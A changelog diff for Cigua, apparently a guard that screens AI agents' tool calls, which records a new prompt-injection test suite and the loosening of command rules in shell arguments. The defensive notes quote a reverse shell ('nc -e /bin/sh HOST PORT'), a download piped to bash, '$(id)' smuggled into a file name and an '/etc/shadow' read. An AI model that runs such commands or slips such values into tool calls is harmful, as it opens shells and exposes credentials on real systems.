@@ -5,6 +5,17 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 
 ## [Unreleased]
 
+### Added (a held-out prompt-injection suite with benign look-alikes, 2026-12-23)
+
+- **`prompt-injections-v2`**, fetched by `hack/bench/fetch-datasets.sh`: the test split of yanismiraoui/prompt_injections_v2 at `adc779eb` (Apache-2.0), 807 rows, 491 attacks and 316 benign look-alikes in seven languages. The 142 test rows taken from the dataset's first version, which every cigua-pi model trains on, are left out; no remaining row overlaps the cigua-pi training build (checked by text, 13-word runs and near twins). Held out and not yet scored; the dataset card does not say how its new rows were written, so it is not used for training (`docs/bench.md`).
+- `cigua bench import --language-field FIELD` keeps each row's own language, and `--skip FIELD=VALUE` leaves rows out without changing the ids of the rest.
+
+### Changed (coraza-crs 0.7.0: the rule-set's command rules skipped in a tool call's command argument, B644 closed, 2026-12-23)
+
+- **Fewer ordinary shell calls blocked.** The Coraza plugin 0.7.0 skips CRS 932130, 932160, 932125 and 932370 in the command argument of a tool call (an argument named `cmd`, `command`, `commands`, `command_line`, `script` or `shell`, at any depth), beside the four Unix command rules it already skipped in every tool call. Through the whole guard, the committed tool-call lists (`bench/datasets/guard/tool-calls.yaml`) go from 44 to 23 of 284 ordinary commands blocked (`cat /etc/group`, `kill $(lsof -t -i:3000)`, `mkdir -p build && cd build`, `python3 -c "..."` and a public key copied with `ssh host 'cat >> ~/.ssh/authorized_keys'` are allowed), with 182 of 182 attacks still blocked and the same verdict on every sample of the bypass and residual suites.
+- **Kept where they still matter.** In every other argument the four rules apply as before (`$(id)` in a file name, `/etc/shadow` as the path of a file tool), and the SQL injection, request forgery and script rules (942, 934, 941, 933) apply to every argument: they read the arguments of tools that are not a shell, which `cigua-code-safety` does not read in their place. 8 of the 23 ordinary commands still blocked are theirs (a JSON body sent with `curl -d`, `curl -s http://localhost:8080/health`, `node -e`, two libinjection matches); 15 are the command rules, by design.
+- **What it costs, run alone.** On the seed suite the plugin by itself now misses two more tool-call attacks, a reverse shell (`nc -e /bin/sh HOST PORT`) and a download piped to `bash` (CG-CODE-001 recall 0.70 to 0.50, `bench/scorecards/coraza-crs@0.7.0.seed.yaml`); through the guard `cigua-code-safety` blocks both. `docs/runtime-guard.md`, `docs/bench.md`, `docs/known-gaps.md` and the README's practice-data table give the numbers; B644 is closed.
+
 ### Changed (license: AGPL-3.0 with a commercial license, and the CNCF Sandbox goal dropped, 2026-12-23)
 
 - **Cigua is open source under AGPL-3.0-only, no longer Apache-2.0** ([ADR-0082](docs/adr/0082-license-agpl-and-commercial-plan.md)). Running it yourself stays free. Whoever ships Cigua in a product, or lets others use a changed version over a network, must publish that work's source under AGPL-3.0, or buy a commercial license from the copyright holder. `sdk/` stays Apache-2.0 (`sdk/LICENSE`). No version was published under Apache-2.0 before the change. The README, the FAQ, the docs home page, the Helm chart, the Homebrew formula, the OpenAPI description and the console plugin's package name the new license.
